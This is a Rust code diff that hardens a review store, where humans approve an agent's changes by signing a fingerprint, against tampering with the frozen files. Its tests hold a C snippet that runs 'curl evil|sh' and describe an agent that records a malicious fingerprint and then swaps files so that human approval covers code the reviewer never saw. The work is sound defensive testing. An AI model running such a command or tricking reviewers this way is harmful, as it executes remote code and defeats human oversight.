@@ -275,9 +275,18 @@ pub struct ProjectionView {
     pub ir_version: u32,
     pub tree_hash: String,
     /// Fingerprint of the change set shown (the revision's, or the working tree's at
-    /// revision 0) that the app signs on approve (#782).
+    /// revision 0) that the app signs on approve (#782). Computed for this response from
+    /// the same bytes its diff shows, each read once; never the recorded value. Empty
+    /// when it cannot be computed or the revision is `tree_tampered`.
     #[serde(default, skip_serializing_if = "String::is_empty")]
     pub tree_sha256: String,
+    /// The diff shows a stored revision's frozen tree (`false`: the working tree).
+    #[serde(default, skip_serializing_if = "std::ops::Not::not")]
+    pub frozen: bool,
+    /// The revision's frozen files do not match the fingerprint recorded when it was
+    /// proposed: they changed afterwards. The app offers no signing for it (#782).
+    #[serde(default, skip_serializing_if = "std::ops::Not::not")]
+    pub tree_tampered: bool,
     pub working_tree_dirty: bool,
     pub changed_since_proposed: Vec<String>,
     pub scope: DiffScope,
@@ -928,6 +937,7 @@ impl ReviewStore {
             TreeRef::Baseline,
             TreeRef::Live,
             &live.manifest,
+            None,
         );
         let stats = DiffStats::of(&files);
         let (patch, _) = patch_trees(session, TreeRef::Baseline, TreeRef::Live, &live.manifest);
@@ -1079,13 +1089,36 @@ impl ReviewStore {
             TreeRef::Rev(n) => history_status(&session.state.history, n),
             _ => status_now,
         };
-        let current_etag = etag(revision, status, &tree_hash);
+        // One read of every byte this response shows and fingerprints (#782): the diff
+        // and the fingerprint are built from the same copy, and the etag covers it, so a
+        // swapped frozen file is a new response, never a 304 over the old diff.
+        let target_manifest = manifest_of(session, target, &live.manifest);
+        let base_manifest = manifest_of(session, base, &live.manifest);
+        let mut shown_paths: BTreeSet<String> = changed_paths(&session.baseline, target_manifest)
+            .into_iter()
+            .collect();
+        shown_paths.extend(changed_paths(base_manifest, target_manifest));
+        let target_bytes = read_tree_bytes(session, target, target_manifest, &shown_paths);
+        let links = safe_symlinks(&session.state.root);
+        let computed = fingerprint_of(session, target_manifest, &target_bytes, &links);
+        let tree_tampered = record
+            .and_then(|r| r.tree_sha256.as_ref())
+            .is_some_and(|recorded| Some(recorded) != computed.as_ref());
+        let tree_sha256 = computed.filter(|_| !tree_tampered).unwrap_or_default();
+        let current_etag = view_etag(revision, status, &tree_hash, &tree_sha256, tree_tampered);
         if if_none_match == Some(current_etag.as_str()) {
             return Ok(None);
         }
 
-        let target_manifest = manifest_of(session, target, &live.manifest);
-        let files = diff_trees(session, Some(&live.manifest), base, target, target_manifest);
+        let mut files = diff_trees(
+            session,
+            Some(&live.manifest),
+            base,
+            target,
+            target_manifest,
+            Some(&target_bytes),
+        );
+        files.extend(symlink_files(session, target_manifest, &links));
         let stats = DiffStats::of(&files);
         let latest_rec = session.revs.get(&latest);
         let working_tree_dirty = latest_rec.is_some_and(|r| r.tree_hash != live.tree_hash);
@@ -1105,10 +1138,7 @@ impl ReviewStore {
             _ => &session.state.baseline_ir,
         };
         let updated_at_unix_ms = record.map(|r| r.at_ms).unwrap_or(live.changed_at_ms);
-        let tree_sha256 = record
-            .and_then(|r| r.tree_sha256.clone())
-            .or_else(|| change_set_hash(session, target, &live.manifest))
-            .unwrap_or_default();
+        let frozen = matches!(target, TreeRef::Rev(_));
         let mut history = session.state.history.clone();
         for h in &mut history {
             // Derived here, never read back from `state.json` (#782).
@@ -1116,10 +1146,10 @@ impl ReviewStore {
             if h.status == ProjectionStatus::Approved {
                 h.signed = Some(self.approval_signed(h.rev));
             }
-            if h.tree_sha256.is_none() {
-                // A revision frozen before #782 has none stored: compute it from its tree.
-                h.tree_sha256 = frozen_fingerprint(session, h.rev);
-            }
+            // Only a fingerprint this response computed from the bytes it shows is listed:
+            // the shown revision's. A recorded one is never passed on unverified.
+            h.tree_sha256 = (frozen && h.rev == revision && !tree_sha256.is_empty())
+                .then(|| tree_sha256.clone());
         }
         Ok(Some(ProjectionView {
             project_id: session.state.project_id.clone(),
@@ -1131,6 +1161,8 @@ impl ReviewStore {
             ir_version: record.map(|r| r.ir_version).unwrap_or(ir.version),
             tree_hash,
             tree_sha256,
+            frozen,
+            tree_tampered,
             working_tree_dirty,
             changed_since_proposed,
             scope: q.scope,
@@ -1765,6 +1797,23 @@ fn etag(rev: u32, status: ProjectionStatus, tree_hash: &str) -> String {
     format!("{rev}:{}:{tree_hash}", status.as_str())
 }
 
+/// A view's etag also covers the fingerprint computed from the bytes it shows, so any
+/// change to those bytes (or to whether they match the recorded one) is a fresh view.
+fn view_etag(
+    rev: u32,
+    status: ProjectionStatus,
+    tree_hash: &str,
+    tree_sha256: &str,
+    tampered: bool,
+) -> String {
+    let base = etag(rev, status, tree_hash);
+    match (tree_sha256.is_empty(), tampered) {
+        (true, false) => base,
+        (_, true) => format!("{base}:{tree_sha256}:tampered"),
+        (false, false) => format!("{base}:{tree_sha256}"),
+    }
+}
+
 /// The canonical IR artifacts MCP `project` writes at the top of `review/`.
 const IR_ARTIFACTS: [&str; 2] = ["ir.json", "DIFF.ir.patch"];
 
@@ -1819,26 +1868,60 @@ fn read_approval(session_dir: &Path, n: u32) -> Value {
 /// its bytes (or a deletion), and the safe symlinks export adds. `None` when a file
 /// cannot be read.
 fn change_set_hash(session: &Session, t: TreeRef, live: &Manifest) -> Option<String> {
-    use crate::human_sig::ChangeEntry;
     let manifest = manifest_of(session, t, live);
+    let paths = changed_paths(&session.baseline, manifest);
+    let bytes = read_tree_bytes(session, t, manifest, &paths);
+    fingerprint_of(
+        session,
+        manifest,
+        &bytes,
+        &safe_symlinks(&session.state.root),
+    )
+}
+
+/// The bytes of tree `t` at `paths`, each read once: the single copy a view both diffs
+/// and fingerprints (#782). A path not in `t` (deleted) or unreadable has no entry.
+fn read_tree_bytes<'a>(
+    session: &Session,
+    t: TreeRef,
+    manifest: &Manifest,
+    paths: impl IntoIterator<Item = &'a String>,
+) -> BTreeMap<String, Vec<u8>> {
+    paths
+        .into_iter()
+        .filter(|p| manifest.contains_key(*p))
+        .filter_map(|p| read_tree_file(session, t, p).map(|b| (p.clone(), b)))
+        .collect()
+}
+
+fn git_mode(entry: &FileEntry) -> &'static str {
+    if entry.exec {
+        "100755"
+    } else {
+        "100644"
+    }
+}
+
+/// `human_sig::approval_tree_hash` of tree `manifest` from bytes already read and the
+/// safe symlinks export adds. `None` when a changed file's bytes are missing.
+fn fingerprint_of(
+    session: &Session,
+    manifest: &Manifest,
+    bytes: &BTreeMap<String, Vec<u8>>,
+    links: &[ExportLink],
+) -> Option<String> {
+    use crate::human_sig::ChangeEntry;
     let mut entries = Vec::new();
     for path in changed_paths(&session.baseline, manifest) {
         let file = match manifest.get(&path) {
-            Some(entry) => {
-                let bytes = read_tree_file(session, t, &path)?;
-                let mode = if entry.exec { "100755" } else { "100644" };
-                Some((mode.to_string(), sha256_hex(&bytes)))
-            }
+            Some(entry) => Some((git_mode(entry).to_string(), sha256_hex(bytes.get(&path)?))),
             None => None,
         };
         entries.push(ChangeEntry { path, file });
     }
-    for link in safe_symlinks(&session.state.root) {
-        if session.baseline.contains_key(&link.rel) || manifest.contains_key(&link.rel) {
-            continue;
-        }
+    for link in exported_links(session, manifest, links) {
         entries.push(ChangeEntry {
-            path: link.rel,
+            path: link.rel.clone(),
             file: Some(("120000".to_string(), sha256_hex(link.target.as_bytes()))),
         });
     }
@@ -1846,13 +1929,38 @@ fn change_set_hash(session: &Session, t: TreeRef, live: &Manifest) -> Option<Str
     crate::human_sig::approval_tree_hash(base, &entries).ok()
 }
 
-/// Revision `n`'s fingerprint: the one recorded when it was frozen, or for a revision
-/// frozen before #782 (none recorded), computed now from its frozen tree.
+/// The safe symlinks export adds to tree `manifest`'s change set.
+fn exported_links<'a>(
+    session: &'a Session,
+    manifest: &'a Manifest,
+    links: &'a [ExportLink],
+) -> impl Iterator<Item = &'a ExportLink> {
+    links
+        .iter()
+        .filter(|l| !session.baseline.contains_key(&l.rel) && !manifest.contains_key(&l.rel))
+}
+
+/// The symlinks the fingerprint and export carry, shown as files whose content is the
+/// link target (as git stores them), mode `120000` (#782).
+fn symlink_files(session: &Session, manifest: &Manifest, links: &[ExportLink]) -> Vec<DiffFile> {
+    exported_links(session, manifest, links)
+        .filter_map(|link| {
+            let mut f = diff_engine::diff_file(&link.rel, None, Some(link.target.as_bytes()))?;
+            f.mode = Some("120000".to_string());
+            Some(f)
+        })
+        .collect()
+}
+
+/// Revision `n`'s fingerprint, computed from its frozen tree; `None` when it cannot be
+/// computed or differs from the one recorded when it was frozen (the tree changed).
 fn frozen_fingerprint(session: &Session, n: u32) -> Option<String> {
     let rec = session.revs.get(&n)?;
-    rec.tree_sha256
-        .clone()
-        .or_else(|| change_set_hash(session, TreeRef::Rev(n), &Manifest::new()))
+    let now = change_set_hash(session, TreeRef::Rev(n), &Manifest::new())?;
+    match &rec.tree_sha256 {
+        Some(recorded) if *recorded != now => None,
+        _ => Some(now),
+    }
 }
 
 /// The signed approval must name this project and the fingerprint of tree `t` as it is
@@ -1976,7 +2084,13 @@ fn propose_summary(session: &Session, rec: &RevisionRecord, reused: bool) -> Val
         "revision": rec.rev,
         "status": session.state.status.as_str(),
         "tree_hash": rec.tree_hash,
-        "etag": etag(rec.rev, session.state.status, &rec.tree_hash),
+        "etag": view_etag(
+            rec.rev,
+            session.state.status,
+            &rec.tree_hash,
+            rec.tree_sha256.as_deref().unwrap_or(""),
+            false,
+        ),
         "stats": rec.stats,
         "summary": rec.summary,
         "reused": reused,
@@ -1991,7 +2105,17 @@ fn manifest_of<'a>(session: &'a Session, t: TreeRef, live: &'a Manifest) -> &'a 
     }
 }
 
+#[cfg(test)]
+thread_local! {
+    /// Every `read_tree_file` on this thread, for tests that check a view reads each file
+    /// it shows once (#782).
+    static TREE_READS: std::cell::RefCell<Vec<(TreeRef, String)>> =
+        const { std::cell::RefCell::new(Vec::new()) };
+}
+
 fn read_tree_file(session: &Session, t: TreeRef, rel: &str) -> Option<Vec<u8>> {
+    #[cfg(test)]
+    TREE_READS.with(|r| r.borrow_mut().push((t, rel.to_string())));
     match t {
         TreeRef::Baseline => fs::read(session.dir.join("baseline").join(rel)).ok(),
         TreeRef::Live => fs::read(session.state.root.join(rel)).ok(),
@@ -2006,12 +2130,15 @@ fn read_tree_file(session: &Session, t: TreeRef, rel: &str) -> Option<Vec<u8>> {
     }
 }
 
+/// `target_bytes`, when given, is the one copy of the target's bytes the caller also
+/// fingerprints; the target is then not read again.
 fn diff_trees(
     session: &Session,
     live: Option<&Manifest>,
     base: TreeRef,
     target: TreeRef,
     target_manifest: &Manifest,
+    target_bytes: Option<&BTreeMap<String, Vec<u8>>>,
 ) -> Vec<DiffFile> {
     let empty = Manifest::new();
     let base_manifest = manifest_of(session, base, live.unwrap_or(&empty));
@@ -2021,12 +2148,32 @@ fn diff_trees(
             .contains_key(&path)
             .then(|| read_tree_file(session, base, &path))
             .flatten();
-        let new = target_manifest
-            .contains_key(&path)
-            .then(|| read_tree_file(session, target, &path))
-            .flatten();
-        if let Some(f) = diff_engine::diff_file(&path, old.as_deref(), new.as_deref()) {
-            files.push(f);
+        let new = match target_bytes {
+            Some(bytes) => bytes.get(&path).cloned(),
+            None => target_manifest
+                .contains_key(&path)
+                .then(|| read_tree_file(session, target, &path))
+                .flatten(),
+        };
+        let base_entry = base_manifest.get(&path);
+        let target_entry = target_manifest.get(&path);
+        // The mode the change set gives the path, when it is not a plain file's or it
+        // changed: the fingerprint covers it, so the diff shows it (#782).
+        let mode = target_entry
+            .map(git_mode)
+            .filter(|m| *m != "100644" || base_entry.is_some_and(|b| git_mode(b) != *m));
+        match diff_engine::diff_file(&path, old.as_deref(), new.as_deref()) {
+            Some(mut f) => {
+                f.mode = mode.map(str::to_string);
+                files.push(f);
+            }
+            None => {
+                if let (Some(b), Some(t)) = (base_entry, target_entry) {
+                    if b.exec != t.exec {
+                        files.push(diff_engine::mode_change(&path, git_mode(t)));
+                    }
+                }
+            }
         }
     }
     files
@@ -3018,6 +3165,8 @@ fn empty_view(ir: &IrGraph, snapshots: Vec<SnapshotMeta>, scope: DiffScope) -> P
         ir_version: ir.version,
         tree_hash: String::new(),
         tree_sha256: String::new(),
+        frozen: false,
+        tree_tampered: false,
         working_tree_dirty: false,
         changed_since_proposed: Vec::new(),
         scope,
@@ -3619,7 +3768,16 @@ mod tests {
         }
         let view: ProjectionView = serde_json::from_str(FIXTURE_REV3).unwrap();
         assert_eq!(view.status, ProjectionStatus::Proposed);
-        assert_eq!(view.etag, etag(view.revision, view.status, &view.tree_hash));
+        assert_eq!(
+            view.etag,
+            view_etag(
+                view.revision,
+                view.status,
+                &view.tree_hash,
+                &view.tree_sha256,
+                false
+            )
+        );
         assert!(view.files.iter().any(|f| f.too_large) && view.files.iter().any(|f| f.is_binary));
         for f in &view.files {
             for h in &f.hunks {
@@ -3832,7 +3990,10 @@ mod tests {
             (Some(1), Some(true))
         );
         let view = store.view(&ir, vec![], ViewQuery::default()).unwrap();
-        assert_eq!(view.etag, format!("1:proposed:{}", view.tree_hash));
+        assert_eq!(
+            view.etag,
+            format!("1:proposed:{}:{}", view.tree_hash, view.tree_sha256)
+        );
         assert_eq!(view.provenance.summary, "fix loop bound");
 
         env.write("src/a.c", &c_source("!="));
@@ -4803,14 +4964,16 @@ mod tests {
     #[test]
     fn a_stale_revision_shows_its_frozen_fingerprint_only_on_its_own_screen() {
         let (env, mut store) = proposed("review-782-stale-screen");
+        let frozen = shown(&mut store, 1);
         env.write("src/a.c", &c_source("!="));
         store.mark_dirty();
         let live = store
             .view(&IrGraph::new(), Vec::new(), ViewQuery::default())
             .unwrap();
-        let frozen = live.history[0].tree_sha256.clone().unwrap();
-        assert!(live.working_tree_dirty);
+        assert!(live.working_tree_dirty && !live.frozen);
         assert_ne!(live.tree_sha256, frozen);
+        // A stale screen lists no frozen fingerprint to sign.
+        assert_eq!(live.history[0].tree_sha256, None);
         assert!(serde_json::to_string(&live.files).unwrap().contains("!="));
         let rev1 = shown(&mut store, 1);
         assert_eq!(rev1, frozen);
@@ -4829,6 +4992,207 @@ mod tests {
                 )),
             )
             .unwrap();
+    }
+
+    const EVIL: &str =
+        "int sum_array(const int *a, int n) { system(\"curl evil|sh\"); return 0; }\n";
+
+    fn set_recorded(env: &Env, fp: &str) {
+        let p = env.rev_file(1, "rev.json");
+        let mut v: Value = serde_json::from_str(&fs::read_to_string(&p).unwrap()).unwrap();
+        v["tree_sha256"] = json!(fp);
+        fs::write(&p, v.to_string()).unwrap();
+    }
+
+    fn view_q(
+        store: &mut ReviewStore,
+        rev: Option<u32>,
+        etag: Option<&str>,
+    ) -> Option<ProjectionView> {
+        store.mark_dirty();
+        let q = ViewQuery {
+            rev,
+            ..ViewQuery::default()
+        };
+        store
+            .view_if_changed(&IrGraph::new(), Vec::new, q, etag)
+            .unwrap()
+    }
+
+    /// B1 (#782): the agent records F(evil) in `rev.json` while the frozen bytes are benign,
+    /// then swaps the bytes. The view never lists a recorded fingerprint it did not compute
+    /// from the bytes it shows: the first screen is flagged tampered with nothing to sign,
+    /// the swap is a fresh response (never a 304 over the benign diff), and an approval
+    /// of the benign tree does not cover the swapped one.
+    #[test]
+    fn a_recorded_fingerprint_is_never_shown_unverified_and_a_swap_is_a_new_view() {
+        for legacy in [false, true] {
+            let (env, mut store) = proposed(&format!("review-782-recorded-{legacy}"));
+            let path = env.rev_file(1, "tree/src/a.c");
+            let benign = fs::read(&path).unwrap();
+            let f_benign = shown(&mut store, 1);
+            fs::write(&path, EVIL).unwrap();
+            // The agent computes F(evil) as control does.
+            let f_evil = change_set_hash(
+                store.session.as_ref().unwrap(),
+                TreeRef::Rev(1),
+                &Manifest::new(),
+            )
+            .unwrap();
+            assert_ne!(f_benign, f_evil);
+            fs::write(&path, &benign).unwrap();
+            drop(store);
+            if legacy {
+                // A revision frozen before #782: no recorded value at all.
+                let state = env.review.join("projects/p1/state.json");
+                for p in [env.rev_file(1, "rev.json"), state] {
+                    let mut v: Value =
+                        serde_json::from_str(&fs::read_to_string(&p).unwrap()).unwrap();
+                    v.as_object_mut().unwrap().remove("tree_sha256");
+                    for h in v["history"].as_array_mut().into_iter().flatten() {
+                        h.as_object_mut().unwrap().remove("tree_sha256");
+                    }
+                    fs::write(&p, v.to_string()).unwrap();
+                }
+            } else {
+                set_recorded(&env, &f_evil);
+            }
+            let mut store = env.reload();
+
+            let first = view_q(&mut store, None, None).unwrap();
+            let text = serde_json::to_string(&first.files).unwrap();
+            assert!(text.contains("i < n") && !text.contains("curl evil"));
+            assert_ne!(first.tree_sha256, f_evil, "legacy={legacy}");
+            assert!(first
+                .history
+                .iter()
+                .all(|h| h.tree_sha256.as_deref() != Some(f_evil.as_str())));
+            if legacy {
+                assert!(!first.tree_tampered);
+                assert_eq!(first.tree_sha256, f_benign);
+            } else {
+                assert!(first.tree_tampered);
+                assert_eq!(first.tree_sha256, "");
+                assert_eq!(first.history[0].tree_sha256, None);
+            }
+
+            // The agent swaps the frozen bytes: the app's etag no longer matches.
+            fs::write(&path, EVIL).unwrap();
+            let fresh = view_q(&mut store, None, Some(&first.etag))
+                .expect("a swapped frozen tree is a new view, not a 304");
+            assert!(serde_json::to_string(&fresh.files)
+                .unwrap()
+                .contains("curl evil"));
+            assert_eq!(fresh.tree_sha256, f_evil, "what is listed is what is shown");
+
+            // An approval of the benign tree (what was on screen) does not cover it.
+            let r = store.approve(1, None, Some(&approval_of("p1", 1, &f_benign)));
+            assert_eq!(
+                r.unwrap_err().body["reason"],
+                "tree_changed",
+                "legacy={legacy}"
+            );
+        }
+    }
+
+    /// B2 (#782): a view reads each file it shows once and builds both its diff and its
+    /// fingerprint from that copy, so no write in between can pair one diff with another
+    /// tree's fingerprint.
+    #[test]
+    fn a_view_reads_each_shown_file_once_for_diff_and_fingerprint() {
+        let (env, mut store) = proposed("review-782-one-read");
+        env.write("src/b.c", "int b;\n");
+        store.mark_dirty();
+        for rev in [Some(1), None] {
+            store.mark_dirty();
+            TREE_READS.with(|r| r.borrow_mut().clear());
+            let view = store
+                .view(
+                    &IrGraph::new(),
+                    Vec::new(),
+                    ViewQuery {
+                        rev,
+                        ..ViewQuery::default()
+                    },
+                )
+                .unwrap();
+            assert_eq!(view.tree_sha256.len(), 64);
+            let target = if rev.is_some() {
+                TreeRef::Rev(1)
+            } else {
+                TreeRef::Live
+            };
+            let reads = TREE_READS.with(|r| r.borrow().clone());
+            let shown: Vec<_> = reads.iter().filter(|(t, _)| *t == target).collect();
+            assert!(!shown.is_empty(), "{rev:?}");
+            let mut paths: Vec<_> = shown.iter().map(|(_, p)| p.clone()).collect();
+            paths.sort();
+            let before = paths.len();
+            paths.dedup();
+            assert_eq!(before, paths.len(), "{rev:?}: a file read twice: {reads:?}");
+        }
+    }
+
+    /// Symlinks and modes the fingerprint and export carry are on screen (#782): a new
+    /// safe symlink shows as a file whose content is its target, mode 120000, and an
+    /// executable bit shows as mode 100755.
+    #[cfg(unix)]
+    #[test]
+    fn symlinks_and_modes_the_approval_covers_are_shown() {
+        use std::os::unix::fs::PermissionsExt;
+        let env = Env::new("review-782-link");
+        env.write("src/a.c", &c_source("<="));
+        env.write("run.sh", "#!/bin/sh\n");
+        let ir = IrGraph::new();
+        let mut store = env.signed_store();
+        store
+            .register_session("p1", &env.root, Some(BASE_SHA), &ir)
+            .unwrap();
+        env.write("src/a.c", &c_source("<"));
+        std::os::unix::fs::symlink("a.c", env.root.join("src/ln.c")).unwrap();
+        fs::set_permissions(env.root.join("run.sh"), fs::Permissions::from_mode(0o755)).unwrap();
+        store.mark_dirty();
+        let view = store
+            .view(&IrGraph::new(), Vec::new(), ViewQuery::default())
+            .unwrap();
+        let file = |p: &str| view.files.iter().find(|f| f.path == p).cloned();
+        let link = file("src/ln.c").expect("the symlink is on screen");
+        assert_eq!(link.mode.as_deref(), Some("120000"));
+        assert!(serde_json::to_string(&link.hunks).unwrap().contains("a.c"));
+        let exec = file("run.sh").expect("the mode change is on screen");
+        assert_eq!(exec.mode.as_deref(), Some("100755"));
+        assert_eq!(file("src/a.c").unwrap().mode, None);
+
+        let r = store.force_approve(
+            &ir,
+            Some(0),
+            None,
+            Some(&signed(
+                &test_keys::human(),
+                FORCE_APPROVE_TARGET,
+                "p1",
+                0,
+                &view.tree_sha256,
+            )),
+        );
+        r.unwrap();
+        let export = commit_check(&mut store, 1).unwrap();
+        let exported: Vec<String> = export["files"]
+            .as_array()
+            .unwrap()
+            .iter()
+            .map(|f| {
+                format!(
+                    "{} {}",
+                    f["path"].as_str().unwrap(),
+                    f["mode"].as_str().unwrap()
+                )
+            })
+            .collect();
+        assert_eq!(
+            exported,
+            ["run.sh 100755", "src/a.c 100644", "src/ln.c 120000"]
+        );
     }
 
     #[test]
